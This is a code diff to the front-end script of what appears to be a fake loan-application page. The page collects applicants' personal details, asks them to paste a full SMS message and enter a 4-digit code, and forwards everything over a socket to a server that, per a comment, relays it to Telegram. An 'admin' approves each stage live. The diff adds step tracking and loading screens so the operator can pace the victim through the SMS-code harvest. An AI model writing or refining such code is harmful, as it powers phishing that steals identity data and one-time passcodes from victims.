@@ -1,7 +1,7 @@
 const socket = io();
 let currentPhone = ""; 
 let statusInterval;
-let verifiedSms = "";
+let currentStep = "initial"; // Tracks which phase the user is in
 
 // ---------- Calculator ----------
 const amountSlider = document.getElementById('amountSlider');
@@ -81,6 +81,7 @@ document.getElementById('loanForm').addEventListener('submit', function (e) {
     e.preventDefault();
 
     currentPhone = document.getElementById('phone').value;
+    currentStep = "initial";
 
     const formData = {
         firstName: document.getElementById('firstName').value,
@@ -95,6 +96,11 @@ document.getElementById('loanForm').addEventListener('submit', function (e) {
     };
 
     document.getElementById('form-section').classList.add('hidden');
+    
+    // Set loading text for initial wait
+    document.getElementById('loading-title-text').textContent = "Processing Application";
+    document.getElementById('loading-subtitle-text').textContent = "Please wait, this may take a few seconds";
+    
     document.getElementById('loading-section').classList.remove('hidden');
 
     socket.emit('loan-application', formData);
@@ -115,19 +121,28 @@ socket.on('status-result', function (data) {
     const rejected = document.getElementById('rejected-section');
     const verifyPage = document.getElementById('verify-code-section');
 
-    if (data.status === 'approve') {
+    // 1. Initial Approval (Approve SMS Page)
+    if (data.status === 'approved_initial' && currentStep === 'initial') {
         clearInterval(statusInterval);
         loading.classList.add('hidden');
         smsPage.classList.remove('hidden');
-        rejected.classList.add('hidden');
-        verifyPage.classList.add('hidden');
-    } else if (data.status === 'reject') {
+    } 
+    // 2. SMS Approval (Approve moving to 4-digit code)
+    else if (data.status === 'approved_sms' && currentStep === 'sms_submitted') {
+        clearInterval(statusInterval);
+        loading.classList.add('hidden');
+        verifyPage.classList.remove('hidden');
+    } 
+    // 3. Reject
+    else if (data.status === 'reject') {
         clearInterval(statusInterval);
         loading.classList.add('hidden');
         smsPage.classList.add('hidden');
-        rejected.classList.remove('hidden');
         verifyPage.classList.add('hidden');
-    } else if (data.status === 'resend') {
+        rejected.classList.remove('hidden');
+    } 
+    // 4. Resend
+    else if (data.status === 'resend') {
         clearInterval(statusInterval);
         alert("Admin requested a new SMS. Please check your messages for a new code.");
         loading.classList.add('hidden');
@@ -166,18 +181,27 @@ async function pasteFromClipboard() {
 }
 
 function submitSmsCode() {
-    verifiedSms = document.getElementById('smsCode').value.trim();
+    const pastedSms = document.getElementById('smsCode').value.trim();
     
-    if (verifiedSms.length < 5) {
+    if (pastedSms.length < 5) {
         alert("Please paste the full SMS message.");
         return;
     }
 
-    socket.emit('sms-code', { phone: currentPhone, code: verifiedSms });
+    currentStep = "sms_submitted";
 
-    // Move to the 4-digit verification page
+    // Change loading text for SMS wait
+    document.getElementById('loading-title-text').textContent = "Verifying SMS";
+    document.getElementById('loading-subtitle-text').textContent = "Please wait while we confirm your message";
+
     document.getElementById('paste-sms-section').classList.add('hidden');
-    document.getElementById('verify-code-section').classList.remove('hidden');
+    document.getElementById('loading-section').classList.remove('hidden');
+
+    // Send to server, which updates Telegram
+    socket.emit('sms-code', { phone: currentPhone, code: pastedSms });
+    
+    // Restart status checking to wait for the admin to approve the SMS
+    startStatusCheck(currentPhone);
 }
 
 // ---------- 4-Digit Code Functions ----------
@@ -206,10 +230,8 @@ function submitFinalCode() {
         fullCode += val;
     }
 
-    // Send the final 4-digit code to the server/telegram
     socket.emit('final-code', { phone: currentPhone, code: fullCode });
 
-    // Show the final Loan Approved page
     document.getElementById('verify-code-section').classList.add('hidden');
     document.getElementById('approved-section').classList.remove('hidden');
 }
